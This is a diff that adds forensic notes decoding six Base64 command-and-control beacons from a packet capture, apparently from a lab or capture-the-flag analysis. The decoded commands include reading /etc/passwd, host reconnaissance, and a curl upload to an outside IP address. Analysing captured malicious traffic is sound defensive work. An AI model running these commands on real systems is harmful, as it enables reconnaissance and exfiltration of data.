@@ -1,0 +1,19 @@
+Base64: d2hvYW1p
+Decoded: whoami
+Source: network-capture.pcap — beacon #1 (t=15.12s) and beacon #4 (t=206.30s)
+
+Base64: Y2F0IC9ldGMvcGFzc3dk
+Decoded: cat /etc/passwd
+Source: network-capture.pcap — beacon #2 (t=79.21s) and beacon #5 (t=270.33s)
+
+Base64: Y3VybCBodHRwOi8vMjAzLjAuMTEzLjg4L3VwbG9hZA==
+Decoded: curl http://203.0.113.88/upload
+Source: network-capture.pcap — beacon #3 (t=142.23s)
+
+Base64: aXBjb25maWcgL2FsbA==
+Decoded: ipconfig /all
+Source: network-capture.pcap — beacon #6 (t=337.38s)
+
+Total beacons observed: 6
+Interval: ~62s (jittered, 60-64s)
+Decoded by: CyberChef (From Base64)
